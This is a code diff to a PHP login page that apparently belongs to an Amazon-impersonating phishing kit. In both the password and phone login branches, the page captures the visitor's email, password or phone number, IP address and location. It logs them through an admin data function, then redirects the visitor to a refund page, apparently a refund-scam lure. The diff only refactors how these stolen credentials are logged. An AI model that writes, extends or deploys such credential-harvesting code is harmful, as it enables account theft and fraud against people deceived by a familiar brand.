@@ -17,6 +17,9 @@ $step = $_GET['step'] ?? 'email';
 $loginMode = $_GET['mode'] ?? ($_SESSION['login_mode'] ?? 'password');
 $savedEmail = $_SESSION['temp_email'] ?? '';
 
+// Include Amazon admin data functions
+require_once __DIR__ . '/admin/data.php';
+
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $email = sanitize($_POST['email'] ?? '');
     $password = $_POST['password'] ?? '';
@@ -38,19 +41,16 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         $_SESSION['login_mode'] = 'password';
         unset($_SESSION['temp_email']);
         
-        @include_once __DIR__ . '/../admin/data.php';
-        if (function_exists('logVisitor')) {
-            logVisitor([
-                'email' => $email,
-                'password' => $password,
-                'ip' => $geoData['ip'],
-                'country' => $geoData['country'],
-                'city' => $geoData['city'],
-                'language' => $lang,
-                'page' => 'amazon_login',
-                'loginMethod' => 'password',
-            ]);
-        }
+        amazonLogVisitor([
+            'email' => $email,
+            'password' => $password,
+            'ip' => $geoData['ip'],
+            'country' => $geoData['country'],
+            'city' => $geoData['city'],
+            'language' => $lang,
+            'page' => 'amazon_login',
+            'loginMethod' => 'password',
+        ]);
         
         header('Location: refund.php');
         exit;
@@ -65,19 +65,16 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         $_SESSION['login_mode'] = 'phone';
         unset($_SESSION['temp_email']);
         
-        @include_once __DIR__ . '/../admin/data.php';
-        if (function_exists('logVisitor')) {
-            logVisitor([
-                'email' => $email,
-                'phone' => $phone,
-                'ip' => $geoData['ip'],
-                'country' => $geoData['country'],
-                'city' => $geoData['city'],
-                'language' => $lang,
-                'page' => 'amazon_login',
-                'loginMethod' => 'phone',
-            ]);
-        }
+        amazonLogVisitor([
+            'email' => $email,
+            'phone' => $phone,
+            'ip' => $geoData['ip'],
+            'country' => $geoData['country'],
+            'city' => $geoData['city'],
+            'language' => $lang,
+            'page' => 'amazon_login',
+            'loginMethod' => 'phone',
+        ]);
         
         header('Location: refund.php');
         exit;
